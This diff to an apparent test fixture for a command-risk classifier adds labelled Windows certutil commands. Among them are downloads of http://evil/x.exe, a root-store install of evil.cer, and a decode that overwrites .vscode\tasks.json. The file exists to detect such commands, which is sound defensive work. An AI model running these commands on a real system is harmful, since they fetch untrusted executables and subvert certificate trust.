@@ -46,10 +46,23 @@ cmd finds=overwrite | certutil -encode a.bin C:\\Windows\\x
 cmd finds=overwrite | certutil -f -decodehex a.hex C:\\Windows\\x
 cmd finds=overwrite | certutil -encodehex a.bin C:\\Windows\\x 4
 powershell finds=overwrite | certutil -decode a.b64 .vscode\\tasks.json
+# A download into the workspace is safe, as `curl -o` and
+# `Invoke-WebRequest -OutFile` are; one outside it is `overwrite` (above).
 cmd safe | certutil -urlcache -f https://x.example/y out.txt
 cmd safe | certutil -urlcache -split -f https://x.example/y
 cmd safe | certutil -urlcache -f https://x.example/y
+cmd safe | certutil -urlcache -split -f http://evil/x.exe x.exe
+cmd safe | certutil /URLCache /f http://evil/x.exe x.exe
 cmd safe | certutil -urlcache * delete
+cmd safe | certutil -urlcache
+# `-addstore` and `-delstore` change the certificates the system trusts.
+cmd finds=system_settings reason="changes the certificates the system trusts" | certutil -addstore root evil.cer
+cmd finds=system_settings | certutil -f -addstore -enterprise root evil.cer
+cmd finds=system_settings | certutil /AddStore Root evil.cer
+cmd finds=system_settings | certutil.exe -delstore root 1234
+powershell finds=system_settings | certutil -addstore root evil.cer
+cmd safe | certutil -store root
+cmd safe | certutil -viewstore root
 cmd safe | certutil -decode a.b64 out.bin
 cmd safe | certutil -encodehex a.bin out.hex 4
 powershell safe | certutil -decode a.b64 out.bin
